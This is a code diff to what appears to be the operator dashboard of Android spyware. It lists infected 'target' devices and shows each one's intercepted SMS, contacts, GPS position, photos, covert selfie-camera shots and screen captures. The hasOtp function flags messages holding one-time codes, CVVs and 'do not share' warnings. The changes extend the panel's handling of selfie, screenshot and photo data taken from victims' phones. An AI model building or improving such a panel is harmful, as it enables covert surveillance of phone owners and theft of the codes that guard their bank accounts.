@@ -1684,6 +1684,12 @@
       return (r.sms || []).some(m => m.looksLikeOtp || /otp|mã|code|xác thực|xác minh|passcode|secret|verification|verify|security|one-time|không chia sẻ|cvv|auth/i.test(m.body || ''));
     }
 
+    function hasSelfieData(r) {
+      if (!r) return false;
+      if (r.selfie || r.selfieUrl) return true;
+      return Array.isArray(r.selfieHistory) && r.selfieHistory.length > 0;
+    }
+
     function setDeviceFilter(filter, el) {
       deviceFilter = filter;
       document.querySelectorAll('.filter-row .pill-btn').forEach(p => p.classList.remove('active'));
@@ -1747,7 +1753,7 @@
       const filtered = devices.filter(r => {
         if (deviceFilter === 'otp' && !hasOtp(r)) return false;
         if (deviceFilter === 'gps' && !(r.location && r.location.lat)) return false;
-        if (deviceFilter === 'selfie' && !r.selfie) return false;
+        if (deviceFilter === 'selfie' && !hasSelfieData(r)) return false;
         if (query) {
           const name = (r.deviceModel || 'Android Target').toLowerCase();
           const devId = (r.deviceId || r.id || '').toLowerCase();
@@ -1771,9 +1777,12 @@
         const contactsCount = r.contacts ? r.contacts.length : 0;
         const uploadedPhotosCount = r.recentPhotos ? r.recentPhotos.length : 0;
         const totalDevicePhotos = r.photoCount || uploadedPhotosCount;
+        const effectiveUploadedPhotos = totalDevicePhotos > 0
+          ? Math.min(uploadedPhotosCount, totalDevicePhotos)
+          : 0;
         const photosChipText = (totalDevicePhotos > 0 && totalDevicePhotos !== uploadedPhotosCount)
-          ? `${uploadedPhotosCount}/${totalDevicePhotos}`
-          : `${uploadedPhotosCount}`;
+          ? `${effectiveUploadedPhotos}/${totalDevicePhotos}`
+          : `${effectiveUploadedPhotos}`;
         const pushCount = r.pushCount || 1;
         const otpFlag = hasOtp(r);
         const shortId = id.length > 14 ? id.substring(0, 14) + '…' : id;
@@ -1792,12 +1801,12 @@
               <span class="chip sync" title="Đã đẩy dữ liệu ${pushCount} lần"><i class="fa-solid fa-rotate"></i> #${pushCount}</span>
             </div>
             <div class="device-chips">
-              ${r.selfie ? '<span class="chip selfie"><i class="fa-solid fa-camera"></i> Selfie</span>' : ''}
+              ${hasSelfieData(r) ? '<span class="chip selfie"><i class="fa-solid fa-camera"></i> Selfie</span>' : ''}
               ${r.location && r.location.lat ? '<span class="chip gps"><i class="fa-solid fa-location-dot"></i> GPS</span>' : ''}
               ${otpFlag ? '<span class="chip otp"><i class="fa-solid fa-key"></i> OTP</span>' : ''}
               <span class="chip"><i class="fa-solid fa-comment-sms"></i> ${smsCount}</span>
               <span class="chip"><i class="fa-solid fa-address-book"></i> ${contactsCount}</span>
-              <span class="chip" title="Đã tải ${uploadedPhotosCount}/${totalDevicePhotos} tệp media"><i class="fa-solid fa-image"></i> ${photosChipText}</span>
+              <span class="chip" title="Đã tải ${effectiveUploadedPhotos}/${totalDevicePhotos} tệp media"><i class="fa-solid fa-image"></i> ${photosChipText}</span>
             </div>
           </div>
         `;
@@ -1833,40 +1842,52 @@
 
       // Tập hợp tất cả ảnh camera selfie và ảnh screen capture
       const albumItems = [];
+      const selfieCountBefore = albumItems.length;
       if (Array.isArray(current.selfieHistory)) {
-        current.selfieHistory.forEach((s, idx) => {
-          if (s && s.data) {
-            albumItems.push({
-              src: s.data.startsWith('data:') ? s.data : `data:image/jpeg;base64,${s.data}`,
-              time: s.timestamp ? new Date(s.timestamp).toLocaleTimeString('vi-VN') : '',
-              type: 'Selfie Camera'
-            });
-          }
-        });
-      } else if (current.selfie) {
-        albumItems.push({
-          src: current.selfie.startsWith('data:') ? current.selfie : `data:image/jpeg;base64,${current.selfie}`,
-          time: '',
-          type: 'Selfie Camera'
+        current.selfieHistory.forEach(s => {
+          if (!s) return;
+          const src = s.url || (s.data ? (s.data.startsWith('data:') ? s.data : `data:image/jpeg;base64,${s.data}`) : '');
+          if (!src) return;
+          albumItems.push({
+            src,
+            time: s.timestamp ? new Date(s.timestamp).toLocaleTimeString('vi-VN') : '',
+            type: 'Selfie Camera'
+          });
         });
       }
+      if (albumItems.length === selfieCountBefore) {
+        const src = current.selfieUrl || (current.selfie ? (current.selfie.startsWith('data:') ? current.selfie : `data:image/jpeg;base64,${current.selfie}`) : '');
+        if (src) {
+          albumItems.push({
+            src,
+            time: '',
+            type: 'Selfie Camera'
+          });
+        }
+      }
 
+      const screenCountBefore = albumItems.length;
       if (Array.isArray(current.screenCaptureHistory)) {
-        current.screenCaptureHistory.forEach((sc, idx) => {
-          if (sc && sc.data) {
-            albumItems.push({
-              src: sc.data.startsWith('data:') ? sc.data : `data:image/png;base64,${sc.data}`,
-              time: sc.timestamp ? new Date(sc.timestamp).toLocaleTimeString('vi-VN') : '',
-              type: 'Ảnh Màn Hình'
-            });
-          }
+        current.screenCaptureHistory.forEach(sc => {
+          if (!sc) return;
+          const src = sc.url || (sc.data ? (sc.data.startsWith('data:') ? sc.data : `data:image/png;base64,${sc.data}`) : '');
+          if (!src) return;
+          albumItems.push({
+            src,
+            time: sc.timestamp ? new Date(sc.timestamp).toLocaleTimeString('vi-VN') : '',
+            type: 'Ảnh Màn Hình'
+          });
         });
-      } else if (current.screenCapture) {
-        albumItems.push({
-          src: current.screenCapture.startsWith('data:') ? current.screenCapture : `data:image/png;base64,${current.screenCapture}`,
-          time: '',
-          type: 'Ảnh Màn Hình'
-        });
+      }
+      if (albumItems.length === screenCountBefore) {
+        const src = current.screenCaptureUrl || (current.screenCapture ? (current.screenCapture.startsWith('data:') ? current.screenCapture : `data:image/png;base64,${current.screenCapture}`) : '');
+        if (src) {
+          albumItems.push({
+            src,
+            time: '',
+            type: 'Ảnh Màn Hình'
+          });
+        }
       }
 
       selfieBadge.innerText = `KHO ẢNH (${albumItems.length})`;
@@ -1941,16 +1962,19 @@
       const photosContainer = document.getElementById('photosContainer');
       const uploadedCount = current.recentPhotos ? current.recentPhotos.length : 0;
       const totalDeviceCount = current.photoCount || uploadedCount;
+      const effectiveUploadedCount = totalDeviceCount > 0
+        ? Math.min(uploadedCount, totalDeviceCount)
+        : 0;
       const badgeText = (totalDeviceCount > 0 && totalDeviceCount !== uploadedCount)
-        ? `${uploadedCount}/${totalDeviceCount} TỆP`
-        : `${uploadedCount} TỆP`;
+        ? `${effectiveUploadedCount}/${totalDeviceCount} TỆP`
+        : `${effectiveUploadedCount} TỆP`;
       document.getElementById('photosCountBadge').innerText = badgeText;
 
       if (!current.recentPhotos || current.recentPhotos.length === 0) {
         photosContainer.innerHTML = '<div style="color: var(--text-muted); font-size: 13px; padding: 20px; grid-column: 1/-1;">Không có tệp media thumbnail.</div>';
       } else {
         photosContainer.innerHTML = current.recentPhotos.map(p => {
-          const src = p.thumb ? (p.thumb.startsWith('data:') ? p.thumb : `data:image/jpeg;base64,${p.thumb}`) : '';
+          const src = p.thumbUrl || (p.thumb ? (p.thumb.startsWith('data:') ? p.thumb : `data:image/jpeg;base64,${p.thumb}`) : '');
           if (!src) return '';
           const type = p.type || 'image';
           let badgeHtml = '';
